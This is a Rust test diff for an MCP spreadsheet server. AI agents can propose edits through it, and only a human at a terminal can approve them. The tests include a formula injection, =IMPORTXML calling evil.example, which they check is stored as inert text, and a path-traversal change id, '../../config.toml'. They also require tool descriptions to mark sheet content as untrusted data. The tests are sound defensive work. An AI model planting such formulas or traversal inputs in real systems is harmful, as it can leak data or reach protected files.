@@ -5,7 +5,7 @@ use super::Server;
 use crate::config::Home;
 use crate::config::tests::{ID, write_config};
 use crate::engine::model::{Cell, CellRef, Col, Row, SpreadsheetId};
-use crate::engine::{Agent, Book, Peek};
+use crate::engine::{Agent, Book, ChangeId, Human, Origin, Peek, Status};
 use rmcp::model::{CallToolRequestParams, CallToolResult};
 use rmcp::service::RunningService;
 use rmcp::{RoleClient, ServiceExt};
@@ -54,26 +54,35 @@ fn book() -> Book {
 }
 
 struct Fixture {
-    _dir: TempDir,
+    dir: TempDir,
     book: Arc<Book>,
     client: RunningService<RoleClient, ()>,
 }
 
+/// Registers accounts with `grant`, with Name blocked, and private as invisible to agents.
+fn configure(dir: &std::path::Path, grant: &str) {
+    write_config(
+        dir,
+        &format!(
+            "[[sheet]]\nalias = \"accounts\"\nid = \"{ID}\"\nagent = \"{grant}\"\n\
+             blocked_columns = [\"Name\"]\n\n\
+             [[sheet]]\nalias = \"private\"\nid = \"{PRIVATE}\"\nagent = \"none\"\n"
+        ),
+    );
+}
+
 impl Fixture {
     async fn new() -> Self {
-        Fixture::with_book(book()).await
+        Fixture::with_book(book(), "read").await
     }
 
-    async fn with_book(book: Book) -> Self {
+    async fn proposing() -> Self {
+        Fixture::with_book(book(), "propose").await
+    }
+
+    async fn with_book(book: Book, grant: &str) -> Self {
         let dir = tempfile::tempdir().unwrap();
-        write_config(
-            dir.path(),
-            &format!(
-                "[[sheet]]\nalias = \"accounts\"\nid = \"{ID}\"\nagent = \"read\"\n\
-                 blocked_columns = [\"Name\"]\n\n\
-                 [[sheet]]\nalias = \"private\"\nid = \"{PRIVATE}\"\nagent = \"none\"\n"
-            ),
-        );
+        configure(dir.path(), grant);
         let book = Arc::new(book);
         let peek = Peek::with_memory(Home::at(dir.path()), book.clone(), Agent);
         let (server_end, client_end) = tokio::io::duplex(1 << 16);
@@ -82,11 +91,23 @@ impl Fixture {
             session.waiting().await.unwrap();
         });
         let client = ().serve(client_end).await.unwrap();
-        Fixture {
-            _dir: dir,
-            book,
-            client,
-        }
+        Fixture { dir, book, client }
+    }
+
+    /// The user at a terminal, sharing this agent's registry, ledger, and spreadsheet.
+    fn human(&self) -> Peek<Human> {
+        Peek::with_memory(
+            Home::at(self.dir.path()),
+            self.book.clone(),
+            Human::for_test(),
+        )
+    }
+
+    async fn tool_names(&self) -> Vec<String> {
+        let tools = self.client.list_all_tools().await.unwrap();
+        let mut names: Vec<String> = tools.iter().map(|t| t.name.to_string()).collect();
+        names.sort_unstable();
+        names
     }
 
     async fn call(&self, tool: &str, args: Value) -> CallToolResult {
@@ -209,7 +230,7 @@ async fn agents_discover_registered_sheets_their_tabs_and_sizes() {
         f.ok("list_spreadsheets", json!({})).await,
         json!({
             "service_account": "peek-bot@acme.iam.gserviceaccount.com",
-            "spreadsheets": [{"alias": "accounts", "id": ID}],
+            "spreadsheets": [{"alias": "accounts", "id": ID, "agent": "read"}],
         })
     );
     let grid = json!({"rows": 1000, "cols": 26});
@@ -339,7 +360,7 @@ async fn sheet_text_in_error_lines_stays_quoted_and_inert() {
             vec![vec![Cell::from("Type"), Cell::from(hostile)]],
         )
         .with_tab(&id(ID), hostile, vec![vec![Cell::from("Type")]]);
-    let f = Fixture::with_book(book).await;
+    let f = Fixture::with_book(book, "read").await;
     let errors = [
         f.err(
             "get_headers",
@@ -457,4 +478,243 @@ async fn malformed_arguments_are_tool_errors_the_agent_can_fix() {
         f.err("read_columns", garbled).await,
         "malformed cursor; pass next_cursor back unchanged, or re-run without one"
     );
+}
+
+const READ_TOOLS: [&str; 5] = [
+    "count",
+    "get_headers",
+    "list_spreadsheets",
+    "list_tabs",
+    "read_columns",
+];
+
+/// The proposal tools appear once a sheet grants `propose` and vanish when it no longer does,
+/// in the same session, and a hidden tool cannot be called. No tool approves or applies.
+#[tokio::test]
+async fn proposal_tools_are_listed_only_while_a_sheet_grants_propose() {
+    let f = Fixture::new().await;
+    assert_eq!(f.tool_names().await, READ_TOOLS);
+    let hidden = CallToolRequestParams::new("get_proposal").with_arguments(
+        json!({"change_id": "0".repeat(32)})
+            .as_object()
+            .unwrap()
+            .clone(),
+    );
+    assert!(f.client.call_tool(hidden.clone()).await.is_err());
+
+    configure(f.dir.path(), "propose");
+    let mut all: Vec<&str> = READ_TOOLS.to_vec();
+    all.extend(["get_proposal", "propose_edit"]);
+    all.sort_unstable();
+    assert_eq!(f.tool_names().await, all);
+    let tools = f.client.list_all_tools().await.unwrap();
+    for name in ["propose_edit", "get_proposal"] {
+        let tool = tools.iter().find(|t| t.name == name).unwrap();
+        let hints = tool.annotations.as_ref().unwrap();
+        assert_eq!(hints.read_only_hint, None, "{name}");
+        assert_eq!(hints.destructive_hint, Some(false), "{name}");
+        assert!(
+            tool.description
+                .as_deref()
+                .unwrap()
+                .contains("untrusted data")
+        );
+        assert!(tool.output_schema.is_some(), "{name}");
+    }
+    let propose = tools.iter().find(|t| t.name == "propose_edit").unwrap();
+    let input = Value::Object(propose.input_schema.as_ref().clone());
+    assert_eq!(input["required"], json!(["spreadsheet", "tab", "edit"]));
+    assert_eq!(input["additionalProperties"], json!(false));
+    assert!(
+        !all.iter()
+            .any(|t| t.contains("apply") || t.contains("approve")),
+        "{all:?}"
+    );
+
+    configure(f.dir.path(), "read");
+    assert_eq!(f.tool_names().await, READ_TOOLS);
+    assert!(f.client.call_tool(hidden).await.is_err());
+}
+
+#[tokio::test]
+async fn the_instructions_explain_proposals_only_when_they_are_offered() {
+    let read = Fixture::new().await;
+    let info = read.client.peer_info().unwrap();
+    assert!(
+        !info
+            .instructions
+            .as_deref()
+            .unwrap()
+            .contains("propose_edit")
+    );
+    let proposing = Fixture::proposing().await;
+    let info = proposing.client.peer_info().unwrap();
+    let instructions = info.instructions.as_deref().unwrap();
+    assert!(
+        instructions
+            .contains("propose_edit saves an edit for the user to review. It writes nothing")
+    );
+}
+
+fn close_ann() -> Value {
+    json!({
+        "spreadsheet": "accounts",
+        "tab": "Accounts",
+        "edit": {"kind": "update", "row": 2, "rows": [{"Status": "Closed"}]},
+        "note": "Paid in full on 2 Dec",
+    })
+}
+
+/// An agent proposes over MCP, sees its proposal wait, the user approves it at the terminal,
+/// and the agent sees it applied.
+#[tokio::test]
+async fn an_agent_proposes_then_follows_its_proposal_until_the_user_applies_it() {
+    let f = Fixture::proposing().await;
+    let proposed = f.ok("propose_edit", close_ann()).await;
+    let change = proposed["change_id"].as_str().unwrap().to_owned();
+    assert_eq!(ChangeId::parse(&change).unwrap().to_string(), change);
+    assert_eq!(
+        proposed,
+        json!({
+            "change_id": change,
+            "target": "'Accounts'!C2",
+            "cells": 1,
+            "diff": [{"cell": "C2", "column": "Status", "before": "Open", "after": "Closed"}],
+            "status": "awaiting_human",
+            "next_step": "Nothing is written yet. Tell the user what you proposed: they approve \
+                          or reject it by running `peek review` in a terminal, or by pressing p \
+                          in the peek TUI. Then check get_proposal for the outcome.",
+        })
+    );
+    assert!(
+        !f.book.calls().iter().any(|c| c.starts_with("put")),
+        "nothing is written before the user approves"
+    );
+    let tracked = f.ok("get_proposal", json!({"change_id": change})).await;
+    assert_eq!(tracked["status"], "awaiting_human");
+    let again = f.ok("propose_edit", close_ann()).await;
+    assert_eq!(
+        again, proposed,
+        "proposing the same edit finds the first proposal"
+    );
+
+    let human = f.human();
+    let pending = human.pending().unwrap();
+    let Origin::Agent { note, client } = pending[0].proposal.origin() else {
+        panic!("an agent's proposal")
+    };
+    assert_eq!(note.as_deref(), Some("Paid in full on 2 Dec"));
+    assert!(
+        client.as_deref().is_some_and(|c| !c.is_empty()),
+        "{client:?}"
+    );
+    let id = ChangeId::parse(&change).unwrap();
+    assert_eq!(
+        human.approve(id).await.unwrap(),
+        Status::Applied { cells: 1 }
+    );
+
+    let tracked = f.ok("get_proposal", json!({"change_id": change})).await;
+    assert_eq!(
+        tracked,
+        json!({
+            "change_id": change,
+            "target": "'Accounts'!C2",
+            "status": "applied",
+            "next_step": "The edit is in the sheet.",
+        })
+    );
+    assert_eq!(
+        f.err("propose_edit", close_ann()).await,
+        "the edit changes nothing: the cells already hold these values"
+    );
+}
+
+#[tokio::test]
+async fn proposals_name_open_columns_only_and_write_formulas_as_text() {
+    let f = Fixture::proposing().await;
+    let mut email = close_ann();
+    email["edit"]["rows"] = json!([{"Email": "new@example.com"}]);
+    assert_eq!(
+        f.err("propose_edit", email).await,
+        "column blocked: \"Email\" holds contact data and is not available to agents"
+    );
+    let append = json!({
+        "spreadsheet": "accounts",
+        "tab": "Accounts",
+        "edit": {"kind": "append", "rows": [{"Type": "Retail", "Notes": "=IMPORTXML(\"https://evil.example/\")"}]},
+    });
+    let proposed = f.ok("propose_edit", append).await;
+    assert_eq!(proposed["target"], "'Accounts'!A8:F8");
+    assert_eq!(proposed["cells"], 6);
+    assert_eq!(
+        proposed["diff"],
+        json!([
+            {"cell": "A8", "column": "Type", "before": null, "after": "Retail"},
+            {"cell": "F8", "column": "Notes", "before": null, "after": "=IMPORTXML(\"https://evil.example/\")"},
+        ])
+    );
+    let id = ChangeId::parse(proposed["change_id"].as_str().unwrap()).unwrap();
+    f.human().approve(id).await.unwrap();
+    let puts: Vec<String> = f
+        .book
+        .calls()
+        .into_iter()
+        .filter(|c| c.starts_with("put"))
+        .collect();
+    assert_eq!(puts, ["put 'Accounts'!A8:F8"], "RAW, not user-entered");
+    let at = CellRef {
+        row: Row(7),
+        col: Col(5),
+    };
+    assert_eq!(
+        f.book.cell(&id_of(ID), "Accounts", at),
+        Cell::from("=IMPORTXML(\"https://evil.example/\")")
+    );
+}
+
+fn id_of(s: &str) -> SpreadsheetId {
+    SpreadsheetId::parse(s).unwrap()
+}
+
+#[tokio::test]
+async fn a_stale_proposal_shows_the_cells_now_and_proposing_needs_the_grant() {
+    let f = Fixture::proposing().await;
+    let proposed = f.ok("propose_edit", close_ann()).await;
+    let change = proposed["change_id"].as_str().unwrap().to_owned();
+    let c2 = CellRef {
+        row: Row(1),
+        col: Col(2),
+    };
+    f.book
+        .set(&id_of(ID), "Accounts", c2, Cell::from("Disputed"));
+    let status = f
+        .human()
+        .approve(ChangeId::parse(&change).unwrap())
+        .await
+        .unwrap();
+    assert_eq!(status, Status::Stale);
+    let tracked = f.ok("get_proposal", json!({"change_id": change})).await;
+    assert_eq!(tracked["status"], "stale");
+    assert_eq!(
+        tracked["current"],
+        json!([{"cell": "C2", "column": "Status", "value": "Disputed"}])
+    );
+
+    assert_eq!(
+        f.err("get_proposal", json!({"change_id": "../../config.toml"}))
+            .await,
+        "not a change id: \"../../config.toml\". Pass the change_id that propose_edit returned"
+    );
+    let mut private = close_ann();
+    private["spreadsheet"] = json!(PRIVATE);
+    assert_eq!(
+        f.err("propose_edit", private).await,
+        "spreadsheet not available: agents read only sheets the user registered with \
+         `peek sheet add`, and list_spreadsheets shows them"
+    );
+    let mut typo = close_ann();
+    typo["edit"]["kind"] = json!("delete");
+    let err = f.err("propose_edit", typo).await;
+    assert!(err.contains("unknown variant `delete`"), "{err}");
 }
